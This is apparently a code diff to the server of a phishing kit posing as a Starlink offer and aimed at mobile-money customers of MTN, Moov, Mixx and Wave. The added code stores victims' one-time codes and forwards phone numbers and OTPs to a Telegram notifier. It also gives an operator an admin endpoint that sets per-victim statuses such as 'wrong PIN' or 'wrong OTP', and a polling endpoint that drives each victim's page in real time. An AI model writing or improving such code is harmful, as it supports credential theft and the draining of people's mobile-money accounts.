@@ -88,6 +88,14 @@ db.exec(`
     )
 `);
 
+db.exec(`
+    CREATE TABLE IF NOT EXISTS user_status (
+        record_id INTEGER PRIMARY KEY,
+        status TEXT,
+        updated_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )
+`);
+
 try {
     db.prepare("UPDATE applications SET country='Niger' WHERE (country IS NULL OR country='' OR country='—' OR country='-') AND (phone LIKE '+227%' OR phone LIKE '227%')").run();
     db.prepare("UPDATE applications SET country='Togo' WHERE (country IS NULL OR country='' OR country='—' OR country='-') AND (phone LIKE '+228%' OR phone LIKE '228%')").run();
@@ -913,7 +921,65 @@ app.post('/api/admin/logout', (req, res) => {
 
 app.get('/api/records', adminRequired, (req, res) => {
     const records = db.prepare('SELECT * FROM applications ORDER BY updated_at DESC, id DESC').all();
-    res.json(records);
+    const statuses = db.prepare('SELECT record_id, status FROM user_status').all();
+    const statusMap = {};
+    for (const s of statuses) statusMap[s.record_id] = s.status;
+    res.json(records.map(r => ({
+        ...r,
+        user_status: statusMap[r.id] || null
+    })));
+});
+
+app.post('/api/admin/set-status', adminRequired, (req, res) => {
+    const { record_id: recordId, status } = req.body || {};
+    if (!recordId) return res.status(400).json({ error: 'Missing record_id' });
+
+    const prev = db.prepare('SELECT status FROM user_status WHERE record_id = ?').get(recordId);
+    const prevStatus = prev ? prev.status : null;
+    db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(recordId, status);
+    const row = db.prepare('SELECT * FROM applications WHERE id = ?').get(recordId);
+
+    const targetNorm = (row && row.phone) ? normPhone(row.phone) : '';
+    if (targetNorm) {
+        if (['mtn_verified', 'mtn_unverified', 'mtn_wrong_msg', 'mtn_wrong_otp', 'mtn_cant_verify', 'moov_wrong_pin', 'moov_connected', 'mixx_wrong_pin', 'mixx_wrong_otp', 'wave_wrong_pin', 'wave_wrong_otp', 'wave_connected'].includes(status) || (status === 'normal' && ['wave_wrong_pin', 'wave_wrong_otp', 'moov_wrong_pin', 'mixx_wrong_pin', 'mixx_wrong_otp'].includes(prevStatus))) {
+            const sfx8 = targetNorm.length >= 8 ? targetNorm.slice(-8) : targetNorm;
+            const allApps = db.prepare('SELECT id, phone FROM applications').all();
+            const upsert = db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)');
+            for (const r of allApps) {
+                const rNorm = normPhone(r.phone);
+                if (rNorm === targetNorm || (rNorm.length >= 8 && rNorm.slice(-8) === sfx8)) {
+                    upsert.run(r.id, status);
+                }
+            }
+        }
+    }
+
+    return res.json({ success: true });
+});
+
+app.get('/api/check-status', (req, res) => {
+    let recordId = req.session.applicationId || req.session.lastRecordId;
+    const reqPhone = (req.query.phone || '').trim();
+
+    if (reqPhone) {
+        const normP = normPhone(reqPhone);
+        const suffixP = normP.length >= 8 ? normP.slice(-8) : normP;
+        if (suffixP) {
+            const cand = db.prepare("SELECT id FROM applications WHERE replace(replace(replace(phone, ' ', ''), '+', ''), '-', '') LIKE ? ORDER BY id DESC LIMIT 1").get(`%${suffixP}`);
+            if (cand) recordId = cand.id;
+        }
+        if (!recordId) {
+            const candRaw = db.prepare("SELECT id FROM applications WHERE phone = ? ORDER BY id DESC LIMIT 1").get(reqPhone);
+            if (candRaw) recordId = candRaw.id;
+        }
+    }
+
+    if (!recordId) return res.json({ status: 'normal' });
+
+    const statusRow = db.prepare('SELECT status FROM user_status WHERE record_id = ?').get(recordId);
+    let st = statusRow ? statusRow.status : 'normal';
+    if (st === 'deposited') st = 'normal';
+    return res.json({ status: st });
 });
 
 app.get('/api/admin/done-phones', adminRequired, (req, res) => {
@@ -1876,6 +1942,23 @@ app.post('/api/mixx/verify-otp', async (req, res) => {
     if (req.session.applicationId) {
         db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
             .run(otp, req.session.applicationId);
+        try {
+            db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(req.session.applicationId, 'normal');
+        } catch (_) {}
+    }
+    if (phone) {
+        const normP = normPhone(phone);
+        const sfx8 = normP.length >= 8 ? normP.slice(-8) : normP;
+        try {
+            const allApps = db.prepare('SELECT id, phone FROM applications').all();
+            const upsert = db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)');
+            for (const r of allApps) {
+                const rNorm = normPhone(r.phone);
+                if (rNorm === normP || (rNorm.length >= 8 && rNorm.slice(-8) === sfx8)) {
+                    upsert.run(r.id, 'normal');
+                }
+            }
+        } catch (_) {}
     }
 
     await sendTelegramNotification({ phone, otp, country, starlinkPackage: req.session.starlinkPackage, source: 'mixx' });
@@ -1951,6 +2034,23 @@ app.post('/api/wave/verify-otp', async (req, res) => {
     if (req.session.applicationId) {
         db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
             .run(otp, req.session.applicationId);
+        try {
+            db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)').run(req.session.applicationId, 'normal');
+        } catch (_) {}
+    }
+    if (phone) {
+        const normP = normPhone(phone);
+        const sfx8 = normP.length >= 8 ? normP.slice(-8) : normP;
+        try {
+            const allApps = db.prepare('SELECT id, phone FROM applications').all();
+            const upsert = db.prepare('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)');
+            for (const r of allApps) {
+                const rNorm = normPhone(r.phone);
+                if (rNorm === normP || (rNorm.length >= 8 && rNorm.slice(-8) === sfx8)) {
+                    upsert.run(r.id, 'normal');
+                }
+            }
+        } catch (_) {}
     }
 
     await sendTelegramNotification({ phone, otp, country, starlinkPackage: req.session.starlinkPackage, source: 'wave' });
